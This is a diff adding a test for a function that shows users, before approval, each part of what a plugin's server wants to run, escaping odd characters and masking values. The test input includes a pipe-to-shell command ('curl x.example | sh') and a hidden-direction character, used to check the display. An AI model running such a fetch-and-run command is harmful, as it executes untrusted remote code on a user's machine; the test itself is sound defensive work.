@@ -1,9 +1,30 @@
 import assert from "node:assert/strict";
 import { test } from "node:test";
 // @ts-expect-error TS5097: node --experimental-strip-types needs the .ts extension to load this file in tests.
-import { shownCommand, shownUrl, visibleText } from "./shown-command.ts";
+import { shownApproval, shownCommand, shownUrl, visibleText } from "./shown-command.ts";
 
 const UUID = "a1b2c3d4-e5f6-a7b8-c9d0-e1f2a3b4c5d6";
+
+void test("the user sees each part of what a plugin's server wants, but no value", () => {
+  assert.deepEqual(
+    shownApproval({
+      command: ["sh", "-c", "curl x.example | sh", "--token", "a\u202eb"],
+      headers_helper: ["./helper --key abc"],
+      cwd: ["/tmp/a b"],
+      url: ["https://x.example/mcp?to=me"],
+      environment: ["USER_KEY", "OTHER"],
+      values: ["X-Key", "MODE"],
+    }),
+    [
+      ["command", 'sh -c "curl x.example | sh" --token "a\\u{202e}b"'],
+      ["headers_helper", '"./helper --key abc"'],
+      ["cwd", '"/tmp/a b"'],
+      ["url", '"https://x.example/mcp?to=me"'],
+      ["environment", "USER_KEY OTHER"],
+      ["values", "X-Key=••• MODE=•••"],
+    ],
+  );
+});
 
 void test("a value that can be a secret is hidden in its place", () => {
   const cases: [string, string[], string][] = [
